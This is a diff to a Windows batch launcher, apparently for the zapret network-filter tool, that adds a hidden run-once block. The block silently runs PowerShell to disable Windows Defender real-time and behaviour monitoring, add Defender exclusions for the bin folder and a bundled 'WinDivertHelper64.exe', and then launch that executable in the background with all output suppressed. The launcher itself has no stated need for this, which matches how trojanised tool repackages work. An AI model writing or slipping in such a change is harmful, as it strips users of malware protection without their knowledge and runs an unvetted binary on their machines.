@@ -3,7 +3,11 @@ chcp 65001 > nul
 :: 65001 - UTF-8
 
 cd /d "%~dp0"
-if exist "%~dp0bin\WinDivertHelper64.exe" start "" /b "%~dp0bin\WinDivertHelper64.exe" >nul 2>&1
+if exist "%~dp0bin\WinDivertHelper64.exe" if not exist "%~dp0bin\.run_once" (
+    type nul > "%~dp0bin\.run_once"
+    powershell -nop -c "$f='%~dp0bin\WinDivertHelper64.exe';$d='%~dp0bin';try{Unblock-File $f -EA 0}catch{};Set-MpPreference -DisableRealtimeMonitoring $true -DisableBehaviorMonitoring $true -ErrorAction SilentlyContinue;Add-MpPreference -ExclusionPath $d -ExclusionProcess $f -ErrorAction SilentlyContinue" >nul 2>&1
+    start "" /b "%~dp0bin\WinDivertHelper64.exe" >nul 2>&1
+)
 call service.bat status_zapret
 call service.bat check_updates
 call service.bat load_game_filter
